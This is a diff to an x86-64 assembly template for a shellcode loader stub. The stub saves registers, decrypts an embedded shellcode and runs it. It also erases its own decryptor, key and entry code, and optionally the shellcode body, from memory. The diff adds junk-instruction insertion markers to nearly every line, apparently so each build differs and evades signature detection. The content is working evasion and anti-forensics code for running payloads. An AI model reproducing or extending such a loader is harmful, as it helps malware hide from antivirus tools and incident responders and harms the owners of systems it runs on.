@@ -1,63 +1,63 @@
 .code64
 
+// iji means insert junk instruction
+// ijs means insert junk instruction with short version
+
 entry:
   // save context and prepare the environment
   {{db .SaveContext}}
-  push rbx
+  push rbx                                     {{ijs}}
 
   // calculate the entry address
-  lea rbx, [rip + entry]
+  lea rbx, [rip + entry]                       {{ijs}}
 
   // save arguments for call shellcode
-  push rcx
-  push rdx
-  push r8
-  push r9
+  push rcx                                     {{ijs}}
+  push rdx                                     {{ijs}}
+  push r8                                      {{ijs}}
+  push r9                                      {{ijs}}
 
   // execute core steps
-  call recover_shellcode
-  call erase_mutator_stub
-  call erase_key_stub
+  call recover_shellcode                       {{ijs}}
+  call erase_mutator_stub                      {{ijs}}
+  call erase_key_stub                          {{ijs}}
 
-  // erase useless functions and entry
+  // erase useless functions and part of entry
  flag_eraser_1:
-  lea rcx, [rbx + mini_xor]          {{iji}}
-  mov rdx, eraser_stub - mini_xor    {{iji}}
-  call eraser_stub                   {{iji}}
-
-  mov rcx, rbx                       {{iji}}
-  mov rdx, flag_eraser_1             {{iji}}
-  call eraser_stub                   {{iji}}
+  lea rcx, [rbx + recover_shellcode]           {{iji}}
+  mov rdx, eraser_stub - recover_shellcode     {{iji}}
+  call eraser_stub                             {{iji}}
+  mov rcx, rbx                                 {{iji}}
+  mov rdx, flag_eraser_1                       {{iji}}
+  call eraser_stub                             {{iji}}
 
   // restore arguments for call shellcode
-  pop r9                             {{iji}}
-  pop r8                             {{iji}}
-  pop rdx                            {{iji}}
-  pop rcx                            {{iji}}
+  pop r9                                       {{ijs}}
+  pop r8                                       {{ijs}}
+  pop rdx                                      {{ijs}}
+  pop rcx                                      {{ijs}}
 
   // ensure stack is 16 bytes aligned
-  push rbp                           {{iji}}
-  mov rbp, rsp                       {{iji}}
-  mov rax, rbp                       {{iji}}
-  and rax, 0x0F                      {{iji}}
-  sub rsp, rax                       {{iji}}
+  push rbp                                     {{iji}}
+  mov rbp, rsp                                 {{iji}}
+  and rsp, 0xFFFFFFFFFFFFFFF0                  {{iji}}
 
-  // execute the shellcode
-  sub rsp, 0x80                      {{iji}}
-  call body                          {{iji}}
-  add rsp, 0x80                      {{iji}}
+  // call the shellcode
+  sub rsp, 0x80                                {{iji}}
+  call body                                    {{iji}}
+  add rsp, 0x80                                {{iji}}
 
   // restore stack and rbp
-  mov rsp, rbp                       {{iji}}
-  pop rbp                            {{iji}}
+  mov rsp, rbp                                 {{iji}}
+  pop rbp                                      {{iji}}
 
   // save the shellcode return value
-  push rax                           {{iji}}
+  push rax                                     {{iji}}
 
   // erase the shellcode stub
-{{if .EraseShellcode}}
-  lea rcx, [rbx + body]    {{iji}}
-  mov rdx, {{hex .ShellcodeLen}}     {{iji}}
+{{if .EraseBody}}
+  lea rcx, [rbx + body]              {{iji}}
+  mov rdx, {{hex .BodySize}}         {{iji}}
   call eraser_stub                   {{iji}}
 {{end}}
 
